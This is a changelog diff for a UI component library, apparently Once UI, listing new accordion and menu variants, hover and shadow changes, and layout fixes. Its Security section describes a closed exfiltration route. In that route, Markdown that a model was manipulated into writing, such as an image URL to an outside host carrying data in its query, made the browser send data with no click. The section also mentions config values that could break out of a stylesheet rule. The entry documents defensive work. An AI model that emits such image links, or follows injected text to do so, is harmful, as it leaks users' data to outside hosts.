@@ -13,6 +13,30 @@ item (see `ROADMAP.md`, Week 4).
 
 ## [Unreleased]
 
+### Security
+
+- `Markdown` and `StreamingMarkdown` load images only from the app's own site by default: a path without a query. An image on another site becomes a link with its alt text, and a video or YouTube URL never plays. Before, `![](https://any-host/a.mp4?d=…)` in text a model was talked into writing made the browser call that host with no click. Pass `allowImage` to allow the hosts you trust; an app that shows remote images in Markdown needs it.
+- The runtime catalog (`CatalogRenderer`, json-render and A2UI) loads images and videos only from the app's own site by default too, in Once UI's catalog and in A2UI's basic one, audio included. A refused one is reported to `onIssue`. `createOnceComponents`, `createOnceA2uiCatalog` and the new `createOnceBasicCatalog` take `allowImage`; an app whose agent shows images from a CDN needs it.
+- `StyleScope` and `ThemeInit` check the names they write into their stylesheet (font roles, scale steps) as they already checked the values, so a stored config cannot close the rule. `Logo` and `Kbar` pass `href` through the same check as every other link.
+
+### Added
+
+- `AccordionGroup` takes `variant`: `"split"` (the new default) is one joined panel whose open row slides apart from the rest, `"cards"` gives every row its own card and lifts the open one, `"lines"` has no box, only hairlines, and `"outline"` is the look it had before.
+- `MegaMenu` takes `panelTransition`: how the open panel changes when the pointer moves to another group. `"scale"` (the default, as before) fades the new panel in from a little smaller, `"fade"` crossfades the two at once, `"slide"` moves the content sideways in the direction you moved while it crossfades, and `"none"` swaps at once. Reduced motion always fades.
+
+### Changed
+
+- `AccordionGroup` looks different by default: the `split` variant, roomier rows (`size` defaults to `l`), and answers in `body-default-m` and a softer colour. Pass `variant="outline"` to keep the old box.
+- Menus hover with one highlight that slides to the row under the pointer, as SegmentedControl's pill slides, instead of each row fading its own fill in. It moves in 140 ms, appears in place when the pointer enters and leaves with it, turns red on a danger row, and only fades under reduced motion. Dropdown, Select, ContextMenu and Submenu lists get it from their panel; keyboard focus keeps the row's own fill and ring, and touch shows no hover.
+- Floating panels read by depth instead of a drawn line. Menus, selects, context menus, submenus and dialogs swap the solid grey border for a faint alpha hairline (`neutral-alpha-weak`) and the new `--shadow-floating` token: a lit top edge and a deep, soft shadow in dark mode, a soft lift in light mode. Menus had no shadow at all before. foundations adds `--shadow-floating` for each theme.
+
+### Fixed
+
+- Breakpoint sizes (`m={{ maxWidth: "100%" }}`, `s={{ minHeight: "20rem" }}`, `aspectRatio`) are in the first paint. They were applied after hydration, so a phone drew the desktop size and then moved, in `HeroSection` and `CtaSection` too. `Flex` and `Grid` now write them as a class that reads the value inside the media query. Numbers and CSS lengths for spacing and offsets still wait for hydration; spacing tokens never did.
+- A `StyleScope` with its own `theme` keeps its `pageBackground`, `surfaceBackground` and seeds inside an app that sets them too. The app's rule used to win there.
+- The typography docs say which variable sets body weight: `--font-body-weight-default`. `--font-weight-body-default` is a plain value no text class reads.
+- blocks: the Help and account menus in `AppShell` no longer draw a horizontal scrollbar on Windows, and stay readable beside a narrow rail.
+
 ## [3.8.0] - 2026-12-21
 
 Core is dependency-free: it drops `clsx`, `date-fns` and `@floating-ui/react-dom` and positions its panels itself. Canvas gets nodes and edges, `Nav` gets flyout groups, fx `GradientFx` gets beams and an aurora preset, every blocks page section gets backdrops, spacing and alignment, apps get `tint` + `emphasis` looks, a glass `TabBar`, `EmptyState` kinds with the app's mascot, app.json `entry`, newsletter blocks, and softer light-mode shadows. Released with fx 3.8.0, foundations 3.8.0, blocks 3.8.0 and native 0.2.0-beta.3.
